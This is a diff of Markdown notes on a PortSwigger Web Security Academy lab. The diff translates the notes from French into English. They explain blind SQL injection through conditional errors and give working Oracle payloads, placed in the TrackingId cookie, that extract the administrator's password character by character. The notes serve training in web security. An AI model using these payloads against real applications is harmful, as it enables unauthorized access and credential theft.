@@ -1,18 +1,37 @@
 ---
+description: >-
+  Blind SQL Injection with Conditional Errors notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Blind SQL Injection with Conditional Errors
 
-# Injection SQL aveugle par erreurs conditionnelles
-
-### Blind SQL injection with conditional errors
+### Blind SQL Injection with Conditional Errors
 
 {% embed url="https://portswigger.net/web-security/sql-injection/blind/lab-conditional-errors" %}
 
-**Contexte :** la valeur du cookie `TrackingId` est injectée dans une requête SQL. L’application ne renvoie pas directement le résultat, mais déclenche une **erreur HTTP 500** quand l’expression SQL provoque une exception (ici `TO_CHAR(1/0)` sur Oracle). On exploite ce canal : _si la condition est vraie → erreur 500_, sinon réponse 200. La base contient une table `users(username, password)`. Objectif : extraire le mot de passe de `administrator` et se connecter.
+**Background:** the value of the `TrackingId` cookie is injected into an SQL query. The application does not return the result directly, but triggers a ** HTTP error 500** when SQL expression causes an exception (here `TO_CHAR(1/0)` on Oracle). We use this string:  if the condition is true → error 500, otherwise answer 200. The base contains a `users(username, password)` table. Objective: To extract the password from `administrator` and connect.
 
-#### Principe technique (rapide)
+#### Principe Technique (rapide)
 
-* On place dans le cookie une expression qui force une erreur si la condition est vraie, par ex. (Oracle) :
+* The cookie contains an expression that forces an error if the condition is true, e.g. (Oracle):
 
 {% code overflow="wrap" %}
 ```sql
@@ -20,12 +39,12 @@ icon: database
 ```
 {% endcode %}
 
-* Si `<condition>` est vraie → requête provoque division par zéro → application renvoie `500` → bit = 1. Sinon `200` → bit = 0.
-* Utiliser `SUBSTR`/`LENGTH` pour extraire caractère par caractère.
+* If `<condition>` is true → request causes division by zero → application returns `500` → bit = 1. Otherwise `200` → bit = 0.
+* Use `SUBSTR`/`LENGTH` to extract character by character.
 
-#### Payloads exemples (Oracle)
+#### Payloads Exemples (Oracle)
 
-*   Vérifier existence de l’utilisateur :
+* Verify the existence of the user:
 
     ```sql
     ' || (SELECT CASE WHEN (SELECT 'a' FROM users WHERE username='administrator') = 'a' THEN TO_CHAR(1/0) ELSE '' END FROM dual) || '
@@ -35,15 +54,15 @@ icon: database
     ```sql
     ' || (SELECT CASE WHEN (SELECT LENGTH(password) FROM users WHERE username='administrator') = 20 THEN TO_CHAR(1/0) ELSE '' END FROM dual) || '
     ```
-*   Tester un caractère à la position i :
+* Test a character in position i:
 
     ```sql
     ' || (SELECT CASE WHEN (SELECT SUBSTR(password, i, 1) FROM users WHERE username='administrator') = 'X' THEN TO_CHAR(1/0) ELSE '' END FROM dual) || '
     ```
 
-(les `FROM dual` / structure peuvent être adaptées selon la requête injectée dans l’application.)
+(`FROM dual` / structure can be adapted according to the request injected into the application.)
 
-### Script automatisé
+### Automated Script
 
 ```python
 #!/usr/bin/env python3
